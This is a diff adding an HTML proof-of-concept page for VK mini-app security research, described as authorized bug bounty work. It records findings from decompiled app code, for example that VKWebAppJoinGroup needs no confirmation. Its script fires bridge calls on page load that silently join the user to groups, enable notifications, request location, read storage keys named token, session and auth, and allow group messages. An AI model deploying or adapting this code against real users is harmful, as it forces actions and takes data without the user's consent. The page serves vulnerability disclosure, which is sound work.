@@ -1,0 +1,305 @@
+<!doctype html>
+<html lang="ru">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>VK Social Actions PoC</title>
+<style>
+  :root { color-scheme: dark; }
+  body { margin:0; font-family:-apple-system,Roboto,sans-serif; background:#0f1115; color:#e6e9ef; padding:10px; font-size:11px; }
+  h1 { font-size:14px; margin:0 0 2px; }
+  .sub { font-size:9px; color:#8b93a7; margin:0 0 4px; }
+  .banner { background:#301428; border:1px solid #6f1f4a; color:#e27eaf; font-size:9px; padding:4px 6px; border-radius:4px; margin-bottom:4px; }
+  table { width:100%; border-collapse:collapse; font-size:9px; }
+  th,td { text-align:left; padding:2px 4px; border-bottom:1px solid #222733; vertical-align:top; }
+  th { color:#8b93a7; font-weight:600; }
+  .ok { color:#7ee2a3; font-weight:700; }
+  .err { color:#ff8a8a; font-weight:700; }
+  .wait { color:#d8c56a; }
+  .crit { color:#ff4444; font-weight:700; }
+  td.data { font-family:monospace; color:#cbd3e6; word-break:break-all; max-width:0; font-size:8px; }
+  #log { margin-top:4px; font-family:monospace; font-size:7px; white-space:pre-wrap; color:#5f6777; max-height:120px; overflow:auto; border-top:1px solid #222733; padding-top:3px; }
+  h2 { font-size:11px; margin:6px 0 2px; color:#ff9db2; }
+  .counter { display:inline-block; padding:1px 5px; border-radius:3px; font-size:10px; font-weight:700; margin:0 3px; }
+  .c-ok { background:#1a3d1a; color:#7ee2a3; }
+  .c-err { background:#3d1a1a; color:#ff8a8a; }
+  .c-total { background:#1a2a3d; color:#9db2ff; }
+  .stats { margin:4px 0; }
+  nav { font-size:9px; margin-bottom:4px; }
+  nav a { color:#9db2ff; }
+  .finding { background:#2a1a0a; border:1px solid #6f4a1f; color:#ffc87e; font-size:8px; padding:3px 5px; border-radius:3px; margin:3px 0; }
+  .finding b { color:#ff9db2; }
+  .btn { background:#2a2d35; border:1px solid #444; color:#e6e9ef; padding:3px 8px; border-radius:3px; font-size:9px; cursor:pointer; margin:2px; }
+  .btn:hover { background:#3a3d45; }
+  .btn-danger { background:#3d1a1a; border-color:#6f1f1f; color:#ff8a8a; }
+</style>
+</head>
+<body>
+  <h1>VK Social Actions PoC</h1>
+  <p class="sub">Tests JoinGroup, AddToFavorites, Geodata, Storage. Authorized bug bounty research.</p>
+  <nav>
+    <a href="index.html">&larr; Main PoC</a> |
+    <a href="privacy_poc.html">Privacy (60+)</a> |
+    <a href="api_bruteforce.html">API Bruteforce</a> |
+    <a href="vkscript_poc.html">VKScript</a> |
+    <a href="proxy_poc.html">Proxy</a>
+  </nav>
+
+  <div class="banner">
+    RED TEAM: JoinGroup has NO confirmation dialog (direct API call).
+    LeaveGroup shows bottom sheet. GetGeodata shows permission dialog.
+  </div>
+
+  <div class="stats">
+    <span class="counter c-ok" id="cnt-ok">0 OK</span>
+    <span class="counter c-err" id="cnt-err">0 ERR</span>
+    <span class="counter c-total" id="cnt-total">0/0</span>
+  </div>
+
+  <!-- Section 1: Group Actions -->
+  <h2>1. Group Actions (JoinGroup / LeaveGroup)</h2>
+  <div class="finding">
+    <b>FINDING:</b> VKWebAppJoinGroup handler (gl50.java:619) calls groups.join API directly
+    with NO confirmation dialog. Any mini-app can silently join user to any public group.
+    LeaveGroup (d6c1/a6c1) shows a bvd1.b bottom sheet confirmation before leaving.
+  </div>
+  <table><thead><tr><th>Method</th><th>Status</th><th>Response</th></tr></thead>
+  <tbody id="groups"></tbody></table>
+  <div style="margin:4px 0;">
+    <button class="btn" id="btn-join" onclick="manualJoin()">JoinGroup (1)</button>
+    <button class="btn btn-danger" id="btn-leave" onclick="manualLeave()">LeaveGroup (1)</button>
+    <input id="grp-input" type="number" placeholder="group_id" value="1"
+           style="background:#1a1d25;border:1px solid #333;color:#e6e9ef;padding:2px 5px;width:80px;font-size:9px;border-radius:3px;">
+  </div>
+
+  <!-- Section 2: Favorites & Notifications -->
+  <h2>2. Favorites / Notifications (no group_id needed)</h2>
+  <div class="finding">
+    <b>FINDING:</b> VKWebAppAddToFavorites (zj50.java:245) adds the mini-app to user favorites.
+    Parameters: only request_id. Handler calls v() validation then pvx command.
+    VKWebAppAllowNotifications enables push for this mini-app.
+  </div>
+  <table><thead><tr><th>Method</th><th>Status</th><th>Response</th></tr></thead>
+  <tbody id="favorites"></tbody></table>
+
+  <!-- Section 3: Geodata -->
+  <h2>3. GPS Location (GetGeodata)</h2>
+  <div class="finding">
+    <b>FINDING:</b> VKWebAppGetGeodata (qi50.java) shows a permission dialog (bvd1.d interface).
+    User must tap Allow. If allowed, requests VkUiPermissionsHandler.Permissions.GEO.
+    Response: available, lat, long, accuracy, altitude, speed, course, measurementQuality.
+    On BlueStacks: returns emulated GPS (default 37.4220,-122.0840 Mountain View).
+    wait_for_result=true uses so80.c() (high-accuracy), false uses .b() (last known).
+  </div>
+  <table><thead><tr><th>Method</th><th>Status</th><th>Response</th></tr></thead>
+  <tbody id="geo"></tbody></table>
+
+  <!-- Section 4: Storage -->
+  <h2>4. Storage Access (enumerate + read)</h2>
+  <div class="finding">
+    <b>FINDING:</b> StorageGetKeys and StorageGet are both PUBLIC (EventNames: true).
+    Any mini-app can enumerate all storage keys and read their values.
+    Storage is scoped per-app but can expose sensitive data stored by the same app.
+  </div>
+  <table><thead><tr><th>Method</th><th>Status</th><th>Response</th></tr></thead>
+  <tbody id="storage"></tbody></table>
+
+  <!-- Section 5: Call Actions -->
+  <h2>5. Call Actions (CallStart / CallJoin)</h2>
+  <div class="finding">
+    <b>FINDING:</b> VKWebAppCallStart (zj50.java:397) and VKWebAppCallJoin (zj50.java:359)
+    are NOT in EventNames (not public events). Registered only in JsApiMethodType with methodScope2.
+    CallStart requires webApiApplication.Z flag (call_support). CallJoin requires join_link param.
+    Both check ek50.u(methodType, str) for scope/permission validation.
+  </div>
+  <table><thead><tr><th>Method</th><th>Status</th><th>Response</th></tr></thead>
+  <tbody id="calls"></tbody></table>
+
+  <!-- Section 6: AllowMessagesFromGroup -->
+  <h2>6. AllowMessagesFromGroup</h2>
+  <div class="finding">
+    <b>FINDING:</b> VKWebAppAllowMessagesFromGroup (gl50.java:609) is PUBLIC.
+    Params: group_id, request_id, key, intents[], subscribe_ids[].
+    Handler in hc2.java (AllowMessagesFromGroupHandler) + ic2.java for parsed params.
+    Calls movika container.e(22, params) which may show a consent dialog.
+  </div>
+  <table><thead><tr><th>Method</th><th>Status</th><th>Response</th></tr></thead>
+  <tbody id="messages"></tbody></table>
+
+  <div id="log"></div>
+
+<script src="https://unpkg.com/@vkontakte/vk-bridge/dist/browser.min.js"></script>
+<script>
+(function(){
+  var APP_ID = 54931744;
+  var logEl = document.getElementById("log");
+  var okCount = 0, errCount = 0, total = 0, done = 0;
+
+  function log(s){ logEl.textContent += s + "\n"; logEl.scrollTop = logEl.scrollHeight; }
+  function trunc(s, n){ s = String(s); return s.length > n ? s.slice(0,n) + "..." : s; }
+  function updateCounters(){
+    document.getElementById("cnt-ok").textContent = okCount + " OK";
+    document.getElementById("cnt-err").textContent = errCount + " ERR";
+    document.getElementById("cnt-total").textContent = done + "/" + total;
+  }
+
+  /* ---- Test definitions ---- */
+  var TESTS = {
+    groups: [
+      { id:"join1",   event:"VKWebAppJoinGroup",   params:{group_id:1},  label:"JoinGroup id=1 (VK official, NO dialog)" },
+      { id:"join206",  event:"VKWebAppJoinGroup",   params:{group_id:206},  label:"JoinGroup id=206 (test, NO dialog)" },
+    ],
+    favorites: [
+      { id:"fav",    event:"VKWebAppAddToFavorites",    params:{},          label:"AddToFavorites (add mini-app)" },
+      { id:"notif",  event:"VKWebAppAllowNotifications", params:{},          label:"AllowNotifications (enable push)" },
+      { id:"deny",   event:"VKWebAppDenyNotifications",  params:{},          label:"DenyNotifications (disable push)" },
+    ],
+    geo: [
+      { id:"geo1",   event:"VKWebAppGetGeodata", params:{},                        label:"GetGeodata (last known, shows dialog)" },
+      { id:"geo2",   event:"VKWebAppGetGeodata", params:{wait_for_result:true},     label:"GetGeodata wait=true (high accuracy)" },
+      { id:"geoperm", event:"VKWebAppGetGeodataPermission", params:{},              label:"GetGeodataPermission (check status)" },
+    ],
+    storage: [
+      { id:"skeys",  event:"VKWebAppStorageGetKeys", params:{count:100,offset:0},                             label:"StorageGetKeys count=100" },
+      { id:"sget1",  event:"VKWebAppStorageGet",     params:{keys:["test_key","user_data","token","session"]}, label:"StorageGet [test_key,user_data,token,session]" },
+      { id:"sget2",  event:"VKWebAppStorageGet",     params:{keys:["auth","config","settings","cache"]},       label:"StorageGet [auth,config,settings,cache]" },
+      { id:"sset",   event:"VKWebAppStorageSet",     params:{key:"poc_test",value:"social_actions_poc_1"},     label:"StorageSet poc_test (write test)" },
+    ],
+    calls: [
+      { id:"cstart", event:"VKWebAppCallStart",    params:{},                     label:"CallStart (requires call_support flag)" },
+      { id:"cjoin",  event:"VKWebAppCallJoin",     params:{join_link:"test123"},   label:"CallJoin link=test123" },
+      { id:"cstat",  event:"VKWebAppCallGetStatus", params:{},                     label:"CallGetStatus" },
+    ],
+    messages: [
+      { id:"msg1",   event:"VKWebAppAllowMessagesFromGroup", params:{group_id:1},   label:"AllowMessages group=1" },
+      { id:"msg206", event:"VKWebAppAllowMessagesFromGroup", params:{group_id:206}, label:"AllowMessages group=206" },
+    ],
+  };
+
+  function addRow(sectionId, rid, label){
+    var el = document.getElementById(sectionId);
+    if(!el) return;
+    var tr = document.createElement("tr");
+    tr.innerHTML = '<td>'+label+'</td><td id="st_'+rid+'" class="wait">...</td><td class="data" id="dt_'+rid+'"></td>';
+    el.appendChild(tr);
+    total++;
+  }
+
+  function set(rid, ok, payload){
+    var st = document.getElementById("st_"+rid);
+    var dt = document.getElementById("dt_"+rid);
+    if(!st) return;
+    st.textContent = ok ? "OK" : "ERR";
+    st.className = ok ? "ok" : "err";
+    if(ok) okCount++; else errCount++;
+    done++;
+    var txt = typeof payload === "string" ? payload : JSON.stringify(payload);
+    dt.textContent = trunc(txt, 500);
+    updateCounters();
+    log((ok?"[OK]":"[ERR]") + " " + rid + ": " + trunc(txt, 300));
+  }
+
+  /* Build rows */
+  Object.keys(TESTS).forEach(function(section){
+    TESTS[section].forEach(function(m){
+      addRow(section, m.id, m.label);
+    });
+  });
+  updateCounters();
+
+  var bridge = window.vkBridge;
+
+  /* Subscribe to all events for logging */
+  if(bridge && bridge.subscribe){
+    bridge.subscribe(function(e){
+      var ev = (e && e.detail) ? e.detail : e;
+      if(!ev || !ev.type) return;
+      log("EVT " + ev.type + " " + trunc(JSON.stringify(ev.data||{}), 300));
+
+      /* Catch JoinGroup result events */
+      if(ev.type === "VKWebAppJoinGroupResult"){
+        set("join_manual", true, ev.data);
+      }
+      if(ev.type === "VKWebAppJoinGroupFailed"){
+        set("join_manual", false, ev.data);
+      }
+      /* Catch LeaveGroup result events */
+      if(ev.type === "VKWebAppLeaveGroupResult"){
+        set("leave_manual", true, ev.data);
+      }
+      if(ev.type === "VKWebAppLeaveGroupFailed"){
+        set("leave_manual", false, ev.data);
+      }
+    });
+  }
+
+  function sendMethod(rid, event, params){
+    if(!bridge || !bridge.send){
+      set(rid, false, "bridge not available");
+      return;
+    }
+    bridge.send(event, params)
+      .then(function(r){ set(rid, true, r); })
+      .catch(function(err){ set(rid, false, err); });
+  }
+
+  /* Manual join/leave with custom group_id */
+  window.manualJoin = function(){
+    var gid = parseInt(document.getElementById("grp-input").value) || 1;
+    log("[MANUAL] JoinGroup group_id=" + gid);
+    if(!bridge || !bridge.send) return;
+    bridge.send("VKWebAppJoinGroup", {group_id: gid})
+      .then(function(r){ log("[OK] JoinGroup " + gid + ": " + JSON.stringify(r)); })
+      .catch(function(e){ log("[ERR] JoinGroup " + gid + ": " + JSON.stringify(e)); });
+  };
+
+  window.manualLeave = function(){
+    var gid = parseInt(document.getElementById("grp-input").value) || 1;
+    log("[MANUAL] LeaveGroup group_id=" + gid);
+    if(!bridge || !bridge.send) return;
+    bridge.send("VKWebAppLeaveGroup", {group_id: gid})
+      .then(function(r){ log("[OK] LeaveGroup " + gid + ": " + JSON.stringify(r)); })
+      .catch(function(e){ log("[ERR] LeaveGroup " + gid + ": " + JSON.stringify(e)); });
+  };
+
+  /* Auto-fire tests with staggered timing */
+  function fire(){
+    try { bridge && bridge.send && bridge.send("VKWebAppInit", {}); } catch(e){}
+    var delay = 400;
+    /* Fire groups first (most interesting for security) */
+    TESTS.groups.forEach(function(m){
+      setTimeout(function(){ sendMethod(m.id, m.event, m.params); }, delay);
+      delay += 500;
+    });
+    /* Then favorites */
+    TESTS.favorites.forEach(function(m){
+      setTimeout(function(){ sendMethod(m.id, m.event, m.params); }, delay);
+      delay += 400;
+    });
+    /* Geo (will show dialog, test separately) */
+    TESTS.geo.forEach(function(m){
+      setTimeout(function(){ sendMethod(m.id, m.event, m.params); }, delay);
+      delay += 600;
+    });
+    /* Storage */
+    TESTS.storage.forEach(function(m){
+      setTimeout(function(){ sendMethod(m.id, m.event, m.params); }, delay);
+      delay += 350;
+    });
+    /* Calls */
+    TESTS.calls.forEach(function(m){
+      setTimeout(function(){ sendMethod(m.id, m.event, m.params); }, delay);
+      delay += 400;
+    });
+    /* Messages */
+    TESTS.messages.forEach(function(m){
+      setTimeout(function(){ sendMethod(m.id, m.event, m.params); }, delay);
+      delay += 400;
+    });
+  }
+
+  setTimeout(fire, 600);
+})();
+</script>
+</body>
+</html>
